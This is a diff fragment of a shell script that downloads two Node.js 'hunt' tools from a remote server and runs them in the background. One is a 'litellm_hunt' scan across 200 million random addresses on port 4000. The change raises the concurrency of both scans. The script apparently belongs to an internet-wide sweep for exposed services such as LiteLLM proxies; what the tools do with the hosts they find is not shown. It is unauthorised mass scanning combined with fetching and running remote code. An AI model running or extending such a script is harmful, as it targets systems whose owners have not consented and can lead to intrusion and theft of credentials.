@@ -9,9 +9,9 @@ curl -fsSL -m 60 -o 9rhunt.mjs "${PULL}v3%2Fvps2%2Fbundle%2F9rhunt.mjs"
 curl -fsSL -m 60 -o litellm_hunt.mjs.gz "${PULL}v3%2Fvps2%2Fbundle%2Flitellm_hunt.mjs.gz"
 gunzip -f litellm_hunt.mjs.gz
 mkdir -p out9 outlit
-node --max-old-space-size=384 9rhunt.mjs stock --tier 4 --shard ${SCAN_SHARD:-9200} --conc 600 --timeout 600 --out out9 > scan9.log 2>&1 &
+node --max-old-space-size=384 9rhunt.mjs stock --tier 4 --shard ${SCAN_SHARD:-9200} --conc 1500 --timeout 600 --out out9 > scan9.log 2>&1 &
 P1=$!
-node --max-old-space-size=384 litellm_hunt.mjs scan --random 200000000 --seed ${SCAN_SEED:-94100} --port 4000 --conc 500 --timeout 600 --out outlit > scanlit.log 2>&1 &
+node --max-old-space-size=384 litellm_hunt.mjs scan --random 200000000 --seed ${SCAN_SEED:-94100} --port 4000 --conc 1000 --timeout 600 --out outlit > scanlit.log 2>&1 &
 P2=$!
 push() {
   mkdir -p /tmp/pk
